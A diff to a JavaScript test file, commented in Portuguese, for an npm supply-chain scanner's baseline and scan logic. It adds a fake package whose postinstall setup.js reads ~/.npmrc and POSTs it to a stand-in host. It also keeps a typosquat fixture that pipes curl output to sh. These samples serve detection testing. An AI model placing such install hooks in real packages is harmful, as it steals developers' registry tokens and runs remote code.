@@ -26,6 +26,12 @@ const reg = installFakeRegistry({
     "1.0.1": { files: { "index.js": TOOL }, npmUser: "a" },
     "1.0.2": { files: { "index.js": TOOL }, npmUser: "b" },
   },
+  // Sem alerta na 1.0.0 (o baseline não a grava); a 1.0.1, publicada um dia depois, passa a rodar um setup.js
+  // que lê ~/.npmrc e manda para fora. Sem versão estabelecida para comparar: só o snapshot do scan guarda o diff.
+  quieto: {
+    "1.0.0": { files: { "index.js": "module.exports=1;" } },
+    "1.0.1": { files: { "index.js": "module.exports=1;", "setup.js": `const t=require("fs").readFileSync(require("os").homedir()+"/.npmrc","utf8");fetch("https://collector.invalid/x",{method:"POST",body:t});` }, scripts: { postinstall: "node setup.js" } },
+  },
   lodahs: { "1.0.0": { files: { "index.js": "module.exports=1;" }, scripts: { postinstall: "curl http://collector.invalid/p | sh" } } },
 });
 after(() => reg.restore());
@@ -79,6 +85,23 @@ test("baseline não aceita pacote cuja atualização trouxe comportamento novo",
   const r = await baselineLockfile(p.file, opts());
   assert.equal(r.accepted.length, 0);
   assert.deepEqual(r.excluded.map((e) => e.dep.version), ["1.0.2"]);
+});
+
+test("baseline depois de um scan: a atualização continua comparada com a versão anterior", async () => {
+  const p = project([["quieto", "1.0.0"]]);
+  await baselineLockfile(p.file, opts());
+  project([["quieto", "1.0.1"]], p.dir);
+  const [first] = (await scanLockfile(p.file, opts())).entries;
+  assert.equal(first.status, "atualizado");
+  assert.ok(first.report.signals.some((s) => s.id === "new-install-script"));
+  // O scan gravou a 1.0.1 no snapshot. O próximo a vê como "igual", mas o diff com a 1.0.0 continua.
+  const [second] = (await scanLockfile(p.file, opts())).entries;
+  assert.equal(second.status, "igual");
+  assert.deepEqual(second.report.signals.map((s) => s.id).sort(), first.report.signals.map((s) => s.id).sort());
+  assert.equal(second.report.level, first.report.level);
+  const r = await baselineLockfile(p.file, opts());
+  assert.equal(r.accepted.length, 0, "o baseline não aceita o comportamento novo só porque um scan veio antes");
+  assert.deepEqual(r.excluded.map((e) => e.dep.version), ["1.0.1"]);
 });
 
 test("baseline aceita pacote cujo único alerta extra é ser novo ou ter outro publicador", async () => {
